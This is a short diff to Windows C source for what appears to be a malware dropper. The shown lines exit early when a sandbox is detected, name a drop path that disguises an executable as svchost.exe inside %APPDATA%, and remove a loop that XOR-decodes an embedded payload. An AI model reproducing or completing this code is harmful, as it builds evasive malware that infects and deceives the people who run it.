@@ -17,8 +17,6 @@ bool is_sandbox() {
 int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
     if (is_sandbox()) return 0;
 
-    // decode payload (XOR 0xAA)
-    for (unsigned int i = 0; i < payload_len; i++) payload[i] ^= 0xAA;
 
     // drop path: %APPDATA%\Microsoft\Windows\Templates\svchost.exe
     char base[MAX_PATH];
